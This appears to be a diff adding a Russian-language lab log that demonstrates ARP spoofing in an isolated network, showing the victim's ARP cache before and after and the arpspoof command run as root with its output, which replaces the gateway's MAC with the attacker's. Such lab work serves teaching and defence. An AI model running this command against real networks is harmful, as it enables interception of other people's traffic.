@@ -1,0 +1,14 @@
+=== ARP-кеш жертвы ДО атаки ===
+gateway.lab2-mitm_mitm_net (10.0.0.2) at e6:46:a9:2d:46:ca [ether]  on eth0
+
+=== Запуск arpspoof на атакующем ===
+root@attacker:/# arpspoof -i eth0 -t 10.0.0.3 10.0.0.2
+2a:9f:4c:6c:4d:a0 8e:bd:bb:9e:1c:1c 0806 42: arp reply 10.0.0.2 is-at 2a:9f:4c:6c:4d:a0
+2a:9f:4c:6c:4d:a0 8e:bd:bb:9e:1c:1c 0806 42: arp reply 10.0.0.2 is-at 2a:9f:4c:6c:4d:a0
+2a:9f:4c:6c:4d:a0 8e:bd:bb:9e:1c:1c 0806 42: arp reply 10.0.0.2 is-at 2a:9f:4c:6c:4d:a0
+
+=== ARP-кеш жертвы ПОСЛЕ атаки ===
+gateway.lab2-mitm_mitm_net (10.0.0.2) at 2a:9f:4c:6c:4d:a0 [ether]  on eth0
+attacker.lab2-mitm_mitm_net (10.0.0.4) at 2a:9f:4c:6c:4d:a0 [ether]  on eth0
+
+(MAC-адрес шлюза 10.0.0.2 подменен на MAC-адрес атакующего 10.0.0.4)
